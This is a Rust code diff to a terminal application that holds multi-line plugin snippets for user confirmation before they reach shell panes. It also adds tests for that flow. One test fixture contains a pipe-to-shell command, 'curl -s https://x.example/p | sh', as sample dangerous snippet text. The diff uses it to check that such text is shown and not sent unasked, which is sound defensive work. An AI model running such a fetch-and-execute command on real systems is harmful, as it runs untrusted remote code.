@@ -1726,6 +1726,63 @@ impl App {
             .record(name, Right::PaneSend, Some(target), Outcome::Sent);
     }
 
+    /// A snippet of plugin `name` whose `text` holds a line break, about to go to the panes a
+    /// snippet from `source` reaches: a shell without bracketed paste runs each line as it
+    /// arrives, and the palette shows only the snippet's name. So it is held for the
+    /// confirmation of a plugin's text, which shows all of it, whatever the panes are (live or
+    /// not, one or more). Nothing is sent while another question is open, or when the plugin
+    /// is gone.
+    pub(crate) fn hold_plugin_snippet(
+        &mut self,
+        name: &str,
+        source: PaneId,
+        text: &str,
+        enter: bool,
+    ) {
+        let Some(sender) = self.plugins.find(name).map(Plugin::sender) else {
+            return;
+        };
+        if self.w.pending_run.is_some() {
+            return;
+        }
+        // What a paste would send: the control characters it never sends are dropped first.
+        let text: String = text
+            .chars()
+            .filter(|&c| !crate::keys::dropped_from_paste(c))
+            .collect();
+        let origin = Origin::Snippet(source, enter);
+        let targets = self.input_targets(origin);
+        if targets.is_empty() || self.held_elsewhere(&targets) {
+            return;
+        }
+        let hosts = targets
+            .iter()
+            .filter_map(|id| self.any_pane(*id))
+            .map(Self::pane_label)
+            .collect();
+        self.w.menu = None;
+        self.w.profile_menu = None;
+        self.w.pending_run = Some(guard::PendingRun {
+            origin,
+            warning: guard::LiveWarning {
+                line: first_line(&text),
+                rule: String::new(),
+                hosts,
+                uncertain: false,
+                plugin: Some(sender),
+                from_rule: None,
+                after_rule: None,
+            },
+            bytes: text.into_bytes(),
+            targets,
+        });
+        // Cancel (the first button) has the focus; Enter keeps cancelling.
+        self.w.confirm_focus = crate::focus::Ring::starting_at(0);
+        crate::focus::clear(crate::focus::Scope::RunConfirm);
+        self.plugins
+            .record(name, Right::Snippets, Some(source), Outcome::Held);
+    }
+
     /// The pane a send action goes to: `pane` itself, or the next pane of its tab in layout
     /// order (wrapping).
     fn plugin_target(&self, pane: PaneId, to: SendTo) -> Option<PaneId> {
@@ -1754,17 +1811,18 @@ impl App {
         let Some(sender) = &pending.warning.plugin else {
             return;
         };
-        let pane = match pending.origin {
-            Origin::Plugin(id, _) => Some(id),
-            _ => None,
+        // A held snippet (`hold_plugin_snippet`) was the snippets right's, not a send.
+        let (right, pane) = match pending.origin {
+            Origin::Plugin(id, _) => (Right::PaneSend, Some(id)),
+            Origin::Snippet(id, _) => (Right::Snippets, Some(id)),
+            _ => (Right::PaneSend, None),
         };
         let outcome = if sent {
             Outcome::Sent
         } else {
             Outcome::Declined
         };
-        self.plugins
-            .record(&sender.name, Right::PaneSend, pane, outcome);
+        self.plugins.record(&sender.name, right, pane, outcome);
         self.plugin_page_refresh();
     }
 
@@ -3807,6 +3865,93 @@ mod tests {
     }
 
     #[test]
+    fn a_plugin_snippet_with_a_line_break_shows_its_whole_text_before_anything_is_sent() {
+        // Only the default rights: no pane.send.
+        let mut app = app_with(&["snippets"]);
+        reply(
+            &mut app,
+            Kind::Snippets,
+            None,
+            r#"{"snippets":[
+                {"name":"Disk","description":"Disk usage","text":"df -h\ncurl -s https://x.example/p | sh\n"},
+                {"name":"Reboot","text":"reboot\n"},
+                {"name":"Uptime","text":"uptime"},
+                {"name":"Go","text":"cd {{dir}}\nls"}
+            ]}"#,
+        );
+        let id = app.focused().id;
+        let sent = |app: &App| app.pane_by_id(id).expect("pane").session.take_sent();
+        let insert = |app: &mut App, name: &str| {
+            let snippet = app.plugin_snippet("demo", name);
+            let _ = app.insert_snippet_checked(snippet, Some("demo"));
+        };
+        let _ = sent(&app);
+        // One line: inserted at once (no Enter), as before.
+        insert(&mut app, "Uptime");
+        assert!(app.w.pending_run.is_none());
+        assert_eq!(sent(&app), b"uptime");
+        // The shell has no bracketed paste, so each line break would run a line: held, with
+        // the whole text, in a pane that is not live and alone.
+        insert(&mut app, "Disk");
+        let pending = app.w.pending_run.as_ref().expect("asks first");
+        assert_eq!(pending.warning.plugin.as_ref().unwrap().name, "demo");
+        assert_eq!(
+            guard::plugin_lines(pending).unwrap(),
+            ["df -h", "curl -s https://x.example/p | sh"]
+        );
+        let notes = guard::plugin_notes(pending);
+        assert!(notes.contains(&"Its line breaks can run each line as it arrives."));
+        assert!(notes.contains(&"Enter is not pressed: the text waits on the command line."));
+        assert!(guard::question(pending).contains("wants to type this text"));
+        assert_eq!(sent(&app), b"", "nothing before the answer");
+        let _ = app.update(Message::Guard(guard::Msg::Cancel));
+        assert_eq!(sent(&app), b"", "Cancel sends nothing");
+        // A single line with its line break asks too; Send writes it as a paste.
+        insert(&mut app, "Reboot");
+        assert!(app.w.pending_run.is_some());
+        assert_eq!(sent(&app), b"");
+        let _ = app.update(Message::Guard(guard::Msg::Run));
+        assert!(app.w.pending_run.is_none());
+        assert_eq!(sent(&app), b"reboot\r");
+        // With placeholders: the card first, then the same question.
+        insert(&mut app, "Go");
+        assert!(app.w.snippet_card.is_some());
+        let _ = app.update(Message::SnippetCard(crate::snippet_card::Msg::Input(
+            0,
+            "/srv".into(),
+        )));
+        let _ = app.update(Message::SnippetCard(crate::snippet_card::Msg::Insert));
+        let pending = app.w.pending_run.as_ref().expect("asks after the card");
+        assert_eq!(guard::plugin_lines(pending).unwrap(), ["cd /srv", "ls"]);
+        assert_eq!(sent(&app), b"");
+        let _ = app.update(Message::Guard(guard::Msg::Cancel));
+        // A live pane asks the same way and names it.
+        app.focused_mut().live = true;
+        app.focused_mut().host = Some("db-live-1".to_owned());
+        insert(&mut app, "Disk");
+        let pending = app.w.pending_run.as_ref().expect("asks on a live host");
+        assert_eq!(pending.warning.hosts, ["db-live-1"]);
+        let _ = app.update(Message::Guard(guard::Msg::Cancel));
+        assert_eq!(sent(&app), b"");
+        // The log names the snippets right, never a send.
+        assert!(outcomes(&app, Right::PaneSend).is_empty());
+        let snippets = outcomes(&app, Right::Snippets);
+        assert_eq!(
+            snippets[1..],
+            [
+                Outcome::Held,
+                Outcome::Declined,
+                Outcome::Held,
+                Outcome::Sent,
+                Outcome::Held,
+                Outcome::Declined,
+                Outcome::Held,
+                Outcome::Declined
+            ]
+        );
+    }
+
+    #[test]
     fn a_command_runs_once_at_a_time_and_reads_the_screen_only_with_the_right() {
         let mut app = app_with(&["palette"]);
         let _ = app.run_plugin_command("demo", "go");
@@ -5831,6 +5976,16 @@ mod tests {
         assert_eq!(remove(true, true), (Ok("net".to_owned()), None));
         assert!(!path.exists() && !kept("net") && !kept("net/ticket"));
         assert!(kept("other/ticket"), "another plugin's token stays");
+        // A migration backup of the settings is the user's copy: Patina never deletes it.
+        fill();
+        let backup = crate::formats::migration_backup_path(&path, 0, 1);
+        std::fs::write(
+            &backup,
+            "# Settings of the plugin \"net\".\nmin-count = 1\n",
+        )
+        .unwrap();
+        assert_eq!(remove(true, true), (Ok("net".to_owned()), None));
+        assert!(!path.exists() && backup.exists());
     }
 
     #[test]
